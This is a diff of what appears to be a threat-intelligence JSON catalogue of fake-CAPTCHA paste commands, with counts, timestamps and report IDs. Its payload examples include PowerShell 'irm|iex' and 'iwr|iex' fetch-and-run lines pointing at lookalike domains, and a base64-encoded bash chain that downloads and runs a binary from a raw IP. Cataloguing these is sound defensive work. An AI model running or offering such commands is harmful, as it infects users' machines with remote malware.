@@ -473,13 +473,11 @@
   },
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 61,
-    "ReportCount": 61,
-    "FirstSeen": "2026-12-08T05:41:43.007000+00:00",
+    "DistinctPayloadCount": 59,
+    "ReportCount": 59,
+    "FirstSeen": "2026-12-08T11:52:51.910000+00:00",
     "LastSeen": "2026-12-15T01:55:05.999000+00:00",
     "ReportIds": [
-      "cmxe9uppp04ri0omlyleu2x12",
-      "cmxeaaf2704vl0omle8vmmyl3",
       "cmxen40hy06130omlmy5cqda7",
       "cmxen4qfm062c0omlavh0oc7x",
       "cmxen50zp062w0oml5yxt1uae",
@@ -580,14 +578,12 @@
       "irm 'cloflare-codes.beer/3391307b41b6502c'|iex;",
       "irm 'cloflare-codes.beer/351ad3c0234cb0f2'|iex;",
       "irm 'cloflare-codes.beer/374ccd64802eab8e'|iex;",
-      "irm 'cloflare-codes.beer/45e1e4b6b1d17806'|iex;",
       "irm 'cloflare-codes.beer/46ec41911a16200f'|iex;",
       "irm 'cloflare-codes.beer/5024b3d8be0f2098'|iex;",
       "irm 'cloflare-codes.beer/52fc2a4064b2f034'|iex;",
       "irm 'cloflare-codes.beer/66b225f389d24edd'|iex;",
       "irm 'cloflare-codes.beer/66d317bee399dadd'|iex;",
       "irm 'cloflare-codes.beer/6871ee4db8c43f75'|iex;",
-      "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
       "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
       "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
       "irm 'cloflare-codes.beer/909a3e5e73ae1be9'|iex;",
@@ -837,13 +833,10 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 20,
-    "FirstSeen": "2026-12-08T05:41:00.353000+00:00",
+    "ReportCount": 17,
+    "FirstSeen": "2026-12-08T06:56:35.988000+00:00",
     "LastSeen": "2026-12-11T22:51:18.530000+00:00",
     "ReportIds": [
-      "cmxe9tssm04qg0oml8h54nqha",
-      "cmxeaa5tl04u90omlnlbdtxss",
-      "cmxeac8j404wh0omloc05bek7",
       "cmxecj0oq05270omlf0iwnv9x",
       "cmxegplz005im0oml37l3lxco",
       "cmxehngmv05sm0oml3psqwtb3",
@@ -1497,19 +1490,6 @@
     ],
     "PayloadExamples": [
       "cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr 'https://serviceverifcaptcho[.]com/tos2.js' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P"
-    ]
-  },
-  {
-    "Pattern": "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS '<URL>' >/dev/null",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-08T05:59:21.318000+00:00",
-    "LastSeen": "2026-12-08T05:59:21.318000+00:00",
-    "ReportIds": [
-      "cmxeahed504za0oml6zcuw81d"
-    ],
-    "PayloadExamples": [
-      "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS 'https://t-trustresnew[.]com/x/wp' >/dev/null"
     ]
   },
   {
